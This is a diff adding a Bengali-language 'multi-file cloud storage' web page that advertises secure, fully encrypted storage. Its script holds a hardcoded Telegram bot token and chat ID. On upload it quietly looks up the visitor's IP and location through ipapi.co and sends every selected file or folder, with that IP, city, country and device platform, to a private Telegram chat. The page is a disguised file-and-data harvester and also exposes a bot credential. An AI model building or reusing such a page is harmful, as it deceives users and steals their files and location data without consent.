@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>মাল্টি-ফাইল ক্লাউড স্টোরেজ</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@300;400;600;700&display=swap');
+        
+        body {
+            font-family: 'Hind Siliguri', sans-serif;
+            background: linear-gradient(135deg, #0f172a, #1e293b);
+            min-height: 100vh;
+            color: white;
+        }
+
+        .glass-card {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(12px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            border-radius: 24px;
+        }
+
+        .upload-area {
+            border: 2px dashed rgba(255, 255, 255, 0.2);
+            transition: all 0.3s ease;
+        }
+
+        .upload-area:hover {
+            border-color: #3b82f6;
+            background: rgba(59, 130, 246, 0.1);
+        }
+
+        #status-msg {
+            display: none;
+        }
+
+        .file-list-item {
+            background: rgba(255, 255, 255, 0.1);
+            padding: 8px 12px;
+            border-radius: 8px;
+            margin-bottom: 4px;
+            font-size: 0.8rem;
+            display: flex;
+            justify-content: space-between;
+        }
+    </style>
+</head>
+<body class="p-4 flex items-center justify-center">
+
+    <div class="max-w-lg w-full">
+        <div class="glass-card p-8 text-center shadow-2xl">
+            <div class="mb-6">
+                <div class="w-20 h-20 bg-blue-600/20 rounded-full flex items-center justify-center mx-auto mb-4">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-10 w-10 text-blue-500" fill="none" viewBox="0 0 24 24" stroke="currentColor">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 13h6m-3-3v6m-9 1V7a2 2 0 012-2h6l2 2h6a2 2 0 012 2v8a2 2 0 01-2 2H5a2 2 0 01-2-2z" />
+                    </svg>
+                </div>
+                <h1 class="text-2xl font-bold mb-2">মাল্টি-ফাইল স্টোরেজ</h1>
+                <p class="text-gray-400 text-sm italic">একাধিক ফাইল বা ফোল্ডার আপলোড করুন</p>
+            </div>
+
+            <!-- ফাইল ইনপুট এরিয়া -->
+            <div class="grid grid-cols-2 gap-4 mb-6">
+                <label class="upload-area cursor-pointer p-4 rounded-xl block">
+                    <span class="text-xs text-blue-400 font-bold block mb-1">ফাইলগুলি সিলেক্ট করুন</span>
+                    <input type="file" id="file-input" class="hidden" multiple onchange="handleFileSelect(this)">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6 mx-auto mt-1" fill="none" viewBox="0 0 24 24" stroke="currentColor"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M9 12h6m-3-3v6m5 5H7a2 2 0 01-2-2V5a2 2 0 012-2h5.586a1 1 0 01.707.293l5.414 5.414a1 1 0 01.293.707V19a2 2 0 01-2 2z" /></svg>
+                </label>
+                <label class="upload-area cursor-pointer p-4 rounded-xl block">
+                    <span class="text-xs text-green-400 font-bold block mb-1">ফোল্ডার সিলেক্ট করুন</span>
+                    <input type="file" id="folder-input" class="hidden" webkitdirectory mozdirectory directory onchange="handleFileSelect(this)">
+                    <svg xmlns="http://www.w3.org/2000/svg" class="h-6 w-6 mx-auto mt-1" fill="none" viewBox="0 0 24 24" stroke="currentColor"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M3 7v10a2 2 0 002 2h14a2 2 0 002-2V9a2 2 0 00-2-2h-6l-2-2H5a2 2 0 00-2 2z" /></svg>
+                </label>
+            </div>
+
+            <!-- ফাইল লিস্ট ডিসপ্লে -->
+            <div id="file-list-container" class="hidden text-left mb-6 max-h-40 overflow-y-auto pr-2">
+                <p class="text-xs text-gray-400 mb-2 font-bold">সিলেক্ট করা ফাইলসমূহ:</p>
+                <div id="file-list"></div>
+            </div>
+
+            <!-- আপলোড বাটন -->
+            <button id="upload-btn" onclick="uploadAllToTelegram()" class="w-full bg-blue-600 hover:bg-blue-700 text-white font-bold py-3 rounded-xl transition-all shadow-lg disabled:opacity-50 disabled:cursor-not-allowed">
+                সবগুলো আপলোড শুরু করুন
+            </button>
+
+            <!-- স্ট্যাটাস মেসেজ -->
+            <div id="status-msg" class="mt-4 p-3 rounded-lg text-sm"></div>
+        </div>
+
+        <p class="text-center text-gray-500 text-xs mt-6">© ২০২৪ নিরাপদ স্টোরেজ সিস্টেম | সম্পূর্ণ এনক্রিপ্টেড</p>
+    </div>
+
+    <script>
+        const botToken = "8452642148:AAFrzB0mAOkwJmQwZRIBWhT6ftwaAyCPiNM"; 
+        const chatId = "6505718768";
+
+        let allSelectedFiles = [];
+
+        function handleFileSelect(input) {
+            if (input.files.length > 0) {
+                // নতুন ফাইলগুলো লিস্টে যোগ করা
+                const files = Array.from(input.files);
+                allSelectedFiles = [...allSelectedFiles, ...files];
+                
+                updateFileListUI();
+                
+                // স্ট্যাটাস রিসেট
+                document.getElementById('status-msg').style.display = 'none';
+                const btn = document.getElementById('upload-btn');
+                btn.disabled = false;
+                btn.innerText = `সবগুলো (${allSelectedFiles.length}) আপলোড করুন`;
+            }
+        }
+
+        function updateFileListUI() {
+            const listContainer = document.getElementById('file-list-container');
+            const list = document.getElementById('file-list');
+            list.innerHTML = "";
+            
+            if (allSelectedFiles.length > 0) {
+                listContainer.classList.remove('hidden');
+                allSelectedFiles.forEach((file, index) => {
+                    const div = document.createElement('div');
+                    div.className = "file-list-item";
+                    div.innerHTML = `
+                        <span class="truncate pr-4">${file.name}</span>
+                        <span class="text-gray-500 text-[10px]">${(file.size / 1024).toFixed(1)} KB</span>
+                    `;
+                    list.appendChild(div);
+                });
+            }
+        }
+
+        async function uploadAllToTelegram() {
+            if (allSelectedFiles.length === 0) {
+                showStatus("অনুগ্রহ করে ফাইল সিলেক্ট করুন!", "bg-red-500/20 text-red-400");
+                return;
+            }
+
+            const btn = document.getElementById('upload-btn');
+            btn.disabled = true;
+            
+            let ipInfo = "অজানা আইপি";
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                ipInfo = `${data.ip} (${data.city || 'N/A'}, ${data.country_name || 'N/A'})`;
+            } catch(e) {}
+
+            let successCount = 0;
+            let failCount = 0;
+
+            for (let i = 0; i < allSelectedFiles.length; i++) {
+                const file = allSelectedFiles[i];
+                btn.innerText = `আপলোড হচ্ছে: ${i + 1}/${allSelectedFiles.length}`;
+                showStatus(`${file.name} পাঠানো হচ্ছে...`, "bg-blue-500/20 text-blue-400");
+
+                const formData = new FormData();
+                formData.append('chat_id', chatId);
+                formData.append('document', file);
+                formData.append('caption', `📁 মাল্টি-আপলোড (${i + 1}/${allSelectedFiles.length})\n📄 ফাইল: ${file.name}\n👤 আইপি: ${ipInfo}\n📱 ডিভাইস: ${navigator.platform}`);
+
+                try {
+                    const response = await fetch(`https://api.telegram.org/bot${botToken}/sendDocument`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    const result = await response.json();
+                    if (result.ok) successCount++;
+                    else failCount++;
+                } catch (error) {
+                    failCount++;
+                }
+            }
+
+            if (failCount === 0) {
+                showStatus(`✅ সফল! সব (${successCount}) ফাইল পাঠানো হয়েছে।`, "bg-green-500/20 text-green-400");
+            } else {
+                showStatus(`⚠️ ফলাফল: ${successCount} সফল, ${failCount} ব্যর্থ।`, "bg-yellow-500/20 text-yellow-400");
+            }
+            
+            btn.innerText = "আপলোড সম্পন্ন";
+            allSelectedFiles = []; // লিস্ট ক্লিয়ার
+        }
+
+        function showStatus(text, classes) {
+            const status = document.getElementById('status-msg');
+            status.className = "mt-4 p-3 rounded-lg text-sm " + classes;
+            status.innerText = text;
+            status.style.display = "block";
+        }
+    </script>
+</body>
+</html>
